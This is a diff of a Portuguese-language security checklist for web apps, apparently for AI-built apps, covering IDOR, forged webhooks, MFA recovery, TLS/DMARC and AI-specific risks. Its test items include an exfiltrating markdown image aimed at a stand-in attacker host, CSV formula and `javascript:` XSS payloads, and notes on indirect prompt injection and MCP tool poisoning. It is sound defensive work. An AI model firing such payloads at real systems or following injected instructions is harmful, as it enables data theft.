@@ -206,7 +206,7 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 ### A. Ataques — como alguém invadiria o app
 1. **/admin direto pela URL** `[ADM]` — abrir rotas admin deslogado e como usuário comum: redireciona/403, e a API por trás também nega (a proteção não pode ser só no front).
 2. **IDOR: trocar o ID na URL/corpo** — pedir recurso de outra conta por GET, PATCH e DELETE: o que se prova é que B **não obtém nem altera** o recurso de A e que a resposta não revela se ele existe (404 é o padrão comum; o status sozinho não prova nada — confira o corpo e o banco depois).
-3. **Chave exposta no front/navegador** — buscar no bundle e no Network: só chave pública (anon/publishable); nenhuma service role, secret de provedor ou token admin. `grep -r "service_role\|sk_live\|secret" dist/`. Inclui a chave do provedor de IA (num estudo de 2026, 63,5% de 444 apps a vazavam no tráfego).
+3. **Chave exposta no front/navegador** — buscar no bundle e no Network: só chave pública (anon/publishable); nenhuma service role, secret de provedor ou token admin. `grep -r "service_role\|sk_live\|secret" dist/`. Inclui a chave do provedor de IA (num estudo de 2026, 282 de 444 apps a expunham).
 4. **Mudar o preço pelo cliente** `[PAG]` — adulterar `amount` no request: o servidor recalcula do banco e ignora o valor do cliente.
 5. **Pedido/cobrança totalmente falso** `[PAG]` — criar pedido com produto inexistente, quantidade negativa, preço zero: recusado por CHECK/validação.
 6. **Pagamento falso / webhook forjado** `[PAG]` — POST no webhook sem assinatura ou com assinatura errada: 401 e nada creditado; com assinatura válida mas pagamento inexistente no provedor: nada creditado (só credita o que a consulta ativa ao provedor confirmar).
@@ -241,7 +241,7 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 200. **DOM XSS, `postMessage` e link do usuário** — URL vinda do usuário só `https:` (nada de `javascript:`/`data:`); todo listener de `message` confere `event.origin`. *Site `javascript:alert(1)` no perfil → não executa; `postMessage` de origem estranha → ignorado.*
 201. **Realtime/WebSocket autorizado por canal e origem** — canal privado por usuário; o servidor confere `Origin` (cross-site WebSocket hijacking). *Usuário B assina o canal de A → recusado; origem estranha → recusada.* No Supabase: canal `private: true` + policies em `realtime.messages`; sem isso, qualquer autenticado entra em canal público.
 202. **Saída da IA é não confiável** `[IA]` — renderizada com sanitização; imagem/link externo em markdown bloqueado ou com clique (`![](https://atacante/?d=SEGREDO)` exfiltra sozinha); nunca vai para SQL, shell, eval ou URL que o servidor busca. *Injeção indireta pedindo imagem para domínio de teste → nenhuma requisição chega lá.*
-203. **Trifeta letal do agente** `[IA]` — nenhum fluxo junta dado privado + conteúdo não confiável + canal de saída sem portão humano. *Tabela das ferramentas × as 3 colunas: nenhuma linha com as 3 sem aprovação.*
+203. **Trifeta letal do agente** `[IA]` (a "lethal trifecta" de Simon Willison) — nenhum fluxo junta dado privado + conteúdo não confiável + canal de saída sem portão humano. *Tabela das ferramentas × as 3 colunas: nenhuma linha com as 3 sem aprovação.*
 204. **MCP e plugin de terceiro** `[IA]` — fonte conhecida, versão fixada, descrição das ferramentas revisada a cada atualização (tool poisoning: 36,5% de sucesso médio no MCPTox). *Lista dos MCPs com versão + diff das descrições.*
 205. **ID público nunca é credencial** — app_id, slug de tenant ou convite reaproveitável não dá acesso nem cria conta verificada; identidade vem da sessão. *Trocar só o id, sem sessão → recusado.*
 206. **Injeção de fórmula no CSV exportado** `[ADM]` — célula que começa com `=`, `+`, `-`, `@`, TAB ou CR ganha apóstrofo (quem abre export costuma ser o admin). *Nome `=HYPERLINK(...)` exportado e aberto no Excel → texto, não fórmula.*
@@ -271,7 +271,7 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 218. **Recurso de auth que você não usa está DESLIGADO** — signup público (em app por convite), login anônimo, magic link, OTP, provedores sociais: o endpoint existe mesmo sem botão na tela. *`POST /auth/v1/signup` num app por convite → recusado.*
 219. **Aleatoriedade criptográfica** — token, convite, OTP e senha temporária nunca de `Math.random()` ou timestamp; use `crypto.randomUUID()`/`getRandomValues()`/`gen_random_uuid()`. *`grep -rn "Math.random" src/` limpo em contexto de segurança.*
 257. **Link com token fora do rastreio de clique e dos scanners** — e-mail com token (reset, magic link, convite) sai SEM click tracking do provedor de e-mail, e o token só é consumido por ação explícita na página (POST, ou token no fragmento `#`): scanner corporativo "clica" antes da pessoa. *O `href` do e-mail recebido aponta direto para o teu domínio; um GET no link não consome o token.*
-258. **Recuperação de MFA que não rebaixa** — perder o MFA não se resolve só com acesso ao e-mail; roteiro escrito e igual ao documentado; códigos de recuperação de uso único mostrados uma vez; admin não aprova o próprio reset; nada de "MFA desliga sozinho após N dias". *Simule a perda numa conta de teste pelo fluxo público.* (Em 1.303 sites, o e-mail bastou em 70% das recuperações.)
+258. **Recuperação de MFA que não rebaixa** — perder o MFA não se resolve só com acesso ao e-mail; roteiro escrito e igual ao documentado; códigos de recuperação de uso único mostrados uma vez; admin não aprova o próprio reset; nada de "MFA desliga sozinho após N dias". *Simule a perda numa conta de teste pelo fluxo público.* (Num estudo com 1.303 sites, das contas que os autores recuperaram, o e-mail bastou em 70,27%.)
 259. **TOTP de uso único na janela** — o mesmo código não é aceito 2 vezes, nem dentro dos 30 s; tolerância de relógio ≤ ±1 passo; segredo TOTP cifrado no servidor. *O mesmo código em duas tentativas seguidas → a 2ª falha.*
 260. **Servidor OAuth próprio endurecido** `[API]` `[IA]` — quando VOCÊ é o authorization server (ex.: conectores MCP): PKCE obrigatório e só `S256`; registro dinâmico (DCR) sem `redirect_uri` arbitrário; a tela de consentimento mostra o redirect exato; código de uso único e curto; token com audiência (RFC 8707; RFC 9700). *4 requisições: sem `code_challenge`, com `plain`, DCR com redirect de atacante, código trocado 2× → todas recusadas.* (B217 é a app como CLIENTE; este é como SERVIDOR.)
 261. **KYC só vale vindo do servidor** — aprovação de identidade muda o estado só por webhook assinado ou consulta servidor-a-servidor, nunca pelo retorno do navegador; o fornecedor declara detecção de injeção de câmera/deepfake, não só liveness. *Forçar no navegador o redirect de "aprovado" → a conta continua pendente.*
@@ -360,7 +360,7 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 ### G. Infra, TLS, DNS, e-mail
 65. **HTTPS/TLS em tudo**: TLS ≥ 1.2, Full (strict), Always-HTTPS, HSTS.
 66. CAA no DNS, DNSSEC.
-67. E-mail: SPF, DKIM, DMARC em progressão none → quarantine → reject. `p=none` protege zero contra falsificação: data marcada para quarantine → reject.
+67. E-mail: SPF, DKIM, DMARC em progressão none → quarantine → reject. `p=none` é só monitoramento — nenhuma política é aplicada (RFC 7489): data marcada para quarantine → reject.
 68. Preview/staging com `noindex` e sem dados reais; domínio de produção separado.
 69. Proteção de borda: WAF, bloqueio geográfico de admin quando faz sentido, modo "under attack" conhecido.
 70. Recursos de "otimização" da CDN conferidos um a um (Rocket Loader, minify, Early Hints, Speed Brain, Bot Fight): **medir o efeito no navegador real** — alguns injetam script de 100–300 ms ou quebram JS.
@@ -474,7 +474,7 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 145. Lighthouse A11y ≥ 95 e axe sem violação séria nas páginas públicas e no fluxo de pagamento.
 
 ### N. Qualidade de código e processo
-146. **SonarQube**: 0 vulnerabilidades reais, 0 hotspots não revisados, bugs de produção triados (§6). Rode DOIS analisadores: pegam conjuntos diferentes, e teste verde não implica segurança.
+146. **SonarQube**: 0 vulnerabilidades reais, 0 hotspots não revisados, bugs de produção triados (§6). Rode DOIS analisadores: um deixa passar o que o outro pega, e teste verde não implica segurança (os dois medidos em código gerado por IA).
 147. **Testes de segurança** automatizados (sabotagem/adversariais) + teste de contrato da API re-rodável.
 148. **Revisão de código** de toda mudança (humano ou IA revisora) antes da main.
 149. **Gestão de vulnerabilidades**: todo achado vira issue com dono, prazo e prova; re-scan após cada lote.
